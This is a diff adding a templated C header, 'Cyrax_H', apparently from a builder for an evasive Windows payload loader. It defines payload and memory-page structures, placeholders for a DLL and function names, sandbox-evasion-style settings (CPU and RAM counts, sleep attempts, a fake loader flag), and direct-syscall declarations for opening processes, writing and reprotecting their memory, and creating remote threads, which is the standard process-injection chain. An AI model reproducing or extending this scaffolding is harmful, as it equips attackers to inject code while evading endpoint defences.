@@ -1,0 +1,90 @@
+#!name##Cyrax_H
+#!itemType##sfile
+#!info##Cyrax Header File.
+#!lang##c
+
+{% if CRX_syscall == "True" or CRX_syscall == "TRUE" %}
+    {% set _CRX_SYSCALL = 1 %}
+{% else %}
+    {% set _CRX_SYSCALL = 0 %}
+{% endif %}
+
+#ifndef CYRAX_H
+#define CYRAX_H
+
+#include "nemo_bag.h"
+
+#define CYRAX_MEMORY_ADDRESS_BUFF_SIZE 1024
+#define CYRAX_MEMORY_PADDING_SIZE 32
+#define CYRAX_MEMORY_TARGET_SIZE 1024
+#define CYRAX_PAYLOAD_FNAME_SIZE 64
+#define CYRAX_PAYLOAD_USE_NEMO_FUNC 0
+#define CYRAX_PAYLOAD_USE_SECOND_FUNC {{CRX_ufunc}}
+#define CYRAX_PAYLOAD_FNAME "{{CRX_fname}}"
+#define CYRAX_PAYLOAD_NEMO_FUNC "nemo"
+#define CYRAX_PROCESS_SCAN_PAUSE 3
+#define CYRAX_PROCESS_SCAN_USE_SLEEP 1
+#define CYRAX_USE_SYSCALL {{_CRX_SYSCALL}}
+#define CYRAX_BALLOC_SIZE 16 * 1024
+#define CYRAX_BALLOC_PART_SIZE 512
+#define CYRAX_CPU_COUNT {{CRX_pnum}}
+#define CYRAX_RAM_COUNT {{CRX_rnum}}
+#define CYRAX_FAKE_LOADER_FLAG 0
+#define CYRAX_SLEEP_ATEMPT 1337
+#define CYRAX_DLL_NAME "{{CRX_dll}}"
+
+typedef enum _MEMORY_INFORMATION_CLASS {
+  MemoryBasicInformation
+} MEMORY_INFORMATION_CLASS;
+
+typedef SIZE_T (*NTypeVirtualQueryEx)(HANDLE, LPCVOID, PMEMORY_BASIC_INFORMATION, SIZE_T);
+typedef NTSTATUS (*NTypeNtQueryVirtualMemory)(HANDLE, PVOID, MEMORY_INFORMATION_CLASS, PVOID, SIZE_T, PSIZE_T);
+typedef NTSTATUS (*NTypeNtProtectVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef void* (*NTypeGetProcAddress)(HMODULE, LPCSTR);
+typedef DWORD (*NTypeGetTempPathA)(DWORD, LPSTR);
+
+
+typedef struct _CYRAX_PAYLOAD {
+    NTypeLdrLoadDll ldr;
+    UNICODE_STRING un_str;
+    HMODULE hmod;
+    NTypeGetProcAddress get_proc;
+    char func_name[CYRAX_PAYLOAD_FNAME_SIZE];
+    uint8_t FLAG_exe_func;
+    void (*std_func)(void);
+    char nemo_func_name[CYRAX_PAYLOAD_FNAME_SIZE];
+    uint8_t FLAG_exe_nemo;
+    uint16_t key_part;
+    void (*nemo_func)(uint16_t kpart);
+} CYRAX_PAYLOAD, *pCYRAX_PAYLOAD;
+
+
+
+
+typedef struct _CYRAX_MEMORY_ADDRESS {
+    PVOID* page_RW[CYRAX_MEMORY_ADDRESS_BUFF_SIZE];
+    PVOID* page_R[CYRAX_MEMORY_ADDRESS_BUFF_SIZE];
+    PVOID* page_RWX[CYRAX_MEMORY_ADDRESS_BUFF_SIZE];
+    uint16_t page_size;
+    uint16_t size_RW;
+    uint16_t size_R;
+    uint16_t size_RWX;
+    void (*Clear)(struct _CYRAX_MEMORY_ADDRESS *cmem);
+} CYRAX_MEMORY_ADDRESS, *pCYRAX_MEMORY_ADDRESS;
+
+// SysCall Variables
+extern uint16_t NDream_ssn_NtOpenProcess;
+extern uint16_t NDream_ssn_NtQueryVirtualMemory;
+extern uint16_t NDream_ssn_NtWriteVirtualMemory;
+extern uint16_t NDream_ssn_NtProtectVirtualMemory;
+extern uint16_t NDream_ssn_NtCreateThreadEx;
+
+// SysCall Functions
+extern NTSTATUS NDream_NtOpenProcess(PHANDLE, ACCESS_MASK, POBJECT_ATTRIBUTES, PCLIENT_ID);
+extern NTSTATUS NDream_NtQueryVirtualMemory(HANDLE, PVOID, MEMORY_INFORMATION_CLASS, PVOID, SIZE_T, PSIZE_T);
+extern NTSTATUS NDream_NtWriteVirtualMemory(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+extern NTSTATUS NDream_NtProtectVirtualMemory(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+extern NTSTATUS NDream_NtCreateThreadEx(PHANDLE, ACCESS_MASK, POBJECT_ATTRIBUTES, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+
+#endif
